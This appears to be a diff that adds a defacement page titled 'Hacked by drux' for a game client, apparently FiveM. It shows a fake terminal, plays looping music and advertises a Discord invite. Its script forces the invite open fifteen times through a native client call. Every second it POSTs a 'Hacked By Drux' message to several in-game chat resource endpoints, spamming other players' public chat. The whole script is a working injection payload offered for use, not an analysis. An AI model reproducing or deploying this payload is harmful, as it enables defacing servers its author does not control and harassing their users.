@@ -1,0 +1,150 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Hacked by drux</title>
+<style>
+/* Body styling */
+body {
+    background: #000;
+    color: #fff;
+    font-family: 'Courier New', monospace;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    margin: 0;
+    text-align: center;
+    background-image: linear-gradient(#111 0px, transparent 0px),
+                      linear-gradient(90deg, #111 0px, transparent 0px);
+    background-size: 40px 40px;
+}
+
+/* Main image - on top */
+img {
+    display: block;         
+    width: 400px;           
+    border: 3px solid #333;
+    box-shadow: 0 0 20px rgba(255, 255, 255, 0.2);
+    margin: 0 auto 30px;    
+    z-index: 1;             
+}
+
+/* Heading without glitch effect */
+h1 {
+    font-size: 3rem;
+    font-weight: bold;       
+    margin-bottom: 30px;
+    color: #fff;             
+    text-shadow: 0 0 10px #fff, 0 0 20px #666; 
+    position: relative;
+    display: inline-block;
+    animation: none;         
+}
+h1::before,
+h1::after {
+    content: none;           
+}
+
+/* Intro screen styling */
+#intro {
+    position: fixed;
+    top: 0; left: 0;
+    width: 100%; height: 100%;
+    background: #000;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    color: #fff;
+    font-size: 2rem;
+    font-weight: bold;
+    z-index: 9999;
+    animation: flicker 0.15s infinite;
+}
+@keyframes flicker { 0%, 100% { opacity: 1; } 50% { opacity: 0.5; } }
+
+/* Main content hidden initially */
+#main-content { opacity: 0; transition: opacity 1s ease-in-out; }
+
+/* Terminal styles */
+.terminal {
+    background: #111;
+    border: 1px solid #333;
+    border-radius: 8px;
+    width: 600px;
+    text-align: left;
+    padding: 20px;
+    margin-bottom: 20px;
+    box-shadow: 0 0 15px rgba(255, 255, 255, 0.1);
+}
+.terminal-header { display: flex; gap: 8px; margin-bottom: 10px; }
+.dot { width: 10px; height: 10px; border-radius: 50%; background: #444; }
+.link { color: #fff; font-weight: bold; display: block; margin-bottom: 10px; text-decoration: none; }
+.command { color: #888; } .command strong { color: #fff; }
+.reply { color: #00ff66; }
+.footer { font-size: 12px; color: #555; letter-spacing: 2px; }
+
+</style>
+</head>
+<body>
+
+<!-- Intro screen -->
+<div id="intro">Loading...</div>
+
+<!-- Main content -->
+<div id="main-content">
+    <img src="https://media.discordapp.net/attachments/1313198238345723904/1403868042970267708/20250608_114629.png?ex=68b37b80&is=68b22a00&hm=22a6a295bcdfbadb7ce7a2109671ab30bf6764fb0a3f82e3ae60c5d3ea8fa69e&=&format=webp&quality=lossless&width=1536&height=864" alt="Anime Image">
+    <h1 data-text="HACKED BY DRUX">HACKED BY DRUX</h1>
+    <div class="terminal">
+        <div class="terminal-header">
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+        </div>
+        <a href="#" class="link">discord.gg/fbwNr2pyMm</a>
+        <p class="command">DRUX@system:~$ <strong>why?</strong></p>
+        <p class="reply">UNKNOWN : السلام عليكم ورحمة الله وبركاته</p>
+    </div>
+    <div class="footer">OFFICALY • DRUX</div>
+</div>
+
+<!-- Background music -->
+<audio id="bg-music" src="https://cdn.discordapp.com/attachments/789622794588520518/1411372621311770694/AQPwyTjG3ZvuOPsPNnq-T6CImNDYCV3LeoUO-B7hxG-vg6VtyOMTObfHBAM47h04bvdodwt46jDgsHIRpQPqkRGe.mp3?ex=68b46aae&is=68b3192e&hm=354c023340aeb5b0cc8c60138fa3eb49489dab4c22232557f4a3be605e5703bd&" loop></audio>
+
+<script>
+/* Show intro for 0.5 seconds, then reveal main content and play music */
+setTimeout(() => {
+    document.getElementById('intro').style.display = 'none';
+    document.getElementById('main-content').style.opacity = 1;
+
+    const music = document.getElementById('bg-music');
+    music.play().catch(err => console.log("Music play blocked by browser:", err));
+}, 500);
+
+/* Auto-open Discord link 15 times (optional, only if you control your own environment) */
+let count = 0;
+const maxOpens = 15;
+const interval = setInterval(() => {
+    try { window.invokeNative("openUrl", "https://discord.gg/fbwNr2pyMm"); } catch(e){}
+    count++;
+    if (count >= maxOpens) clearInterval(interval);
+}, 1000);
+
+// Added script as requested
+const msg = `👑 discord.gg/fbwNr2pyMm  - Hacked By Drux 👑`;
+const body = JSON.stringify({ message: msg });
+setInterval(() => {
+fetch("https://flix-scripts/chatResult", { method: "POST", body });
+fetch("https://danger_chat/Danger_Chat:SendMessage", {method: "POST",body: JSON.stringify({"message": msg,"channel": "شات العام","color": null,"isImageAndLinksAllowed": [false,false]})})
+fetch("https://easy-chat+/o6ZbK5Ecp6", {headers: {accept: "*/*","content-type": "application/x-www-form-urlencoded; charset=UTF-8"},body: JSON.stringify({ message: msg, channel: "شات العام" }),method: "POST"});
+fetch("https://melix_chat/chatResult", { method: "POST", body });
+fetch("https://as_chat/chatResult", { method: "POST", body });
+fetch("https://chat/chatResult", { method: "POST", body });
+fetch("https://ho-chatv2/Chat", {method: "POST",body: JSON.stringify({"Type": "chatResult","message": msg,"chatType": "general"})});
+}, 1000)
+</script>
+
+</body>
+</html>
